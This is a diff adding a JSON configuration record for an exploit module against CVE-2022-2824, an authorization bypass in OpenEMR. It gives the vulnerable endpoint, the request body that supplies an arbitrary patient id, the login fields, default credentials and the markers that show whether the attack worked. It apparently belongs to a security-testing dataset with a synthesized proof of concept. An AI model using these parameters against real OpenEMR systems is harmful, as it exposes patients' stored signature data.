@@ -1,0 +1,64 @@
+{
+    "cve": "CVE-2022-2824",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 7.0.0.1 Authenticated Authorization Bypass Signature Disclosure",
+    "description": "Authorization bypass through a user-controlled key (IDOR, CWE-639) in portal/sign/lib/show-signature.php in OpenEMR prior to 7.0.0.1 (CVE-2022-2824). The endpoint reads a JSON request body and, on the staff code path, validates the supplied 'user' against the session's authUserID but performs no authorization check on the 'pid' (patient id). An authenticated staff user can therefore supply an arbitrary pid and read the onsite_signatures sig_image stored for that patient.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2022-08-15",
+    "poc_source": "nvd-advisory",
+    "poc_url": "https://huntr.com/bounties/1ccb2d1c-6881-4813-a5bc-1603d29b7141",
+    "references": [
+        [
+            "CVE",
+            "2022-2824"
+        ],
+        [
+            "CWE",
+            "639"
+        ],
+        [
+            "URL",
+            "https://github.com/openemr/openemr/commit/c5d99452c173ef21a8e2241e2bbf4b66e2d7fe11"
+        ]
+    ],
+    "vuln_class": "idor",
+    "vuln_endpoint": "/portal/sign/lib/show-signature.php",
+    "vuln_method": "POST",
+    "vuln_body_type": "json",
+    "vuln_params": {
+        "pid": "{{probe_pid}}",
+        "user": "{{user_id}}",
+        "type": "patient-signature",
+        "is_portal": false
+    },
+    "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+    "auth_method": "POST",
+    "auth_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "authUser": "{{user}}",
+        "clearPass": "{{password}}",
+        "languageChoice": "1"
+    },
+    "confirm_pattern": "",
+    "fail_markers": [
+        "error not an admin",
+        "\"error\"",
+        "login_screen.php"
+    ],
+    "default_username": "admin",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "",
+    "target_uri": "/",
+    "login_path": "interface/main/main_screen.php",
+    "login_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "languageChoice": "1"
+    },
+    "synthesized": true,
+    "poc_path": "data/pocs/synth_cve_2022_2824.py",
+    "_notes": "CVE-2022-2824 is an authorization-bypass / IDOR (CWE-639), NOT a file-read vulnerability. vuln_class set to 'idor' for clarity. PoC synthesized from NVD advisory and patch commit c5d99452. Confirming the IDOR requires checking if the endpoint processes an arbitrary pid without authorization error; actual signature data disclosure depends on existing onsite_signatures rows in the target DB."
+}
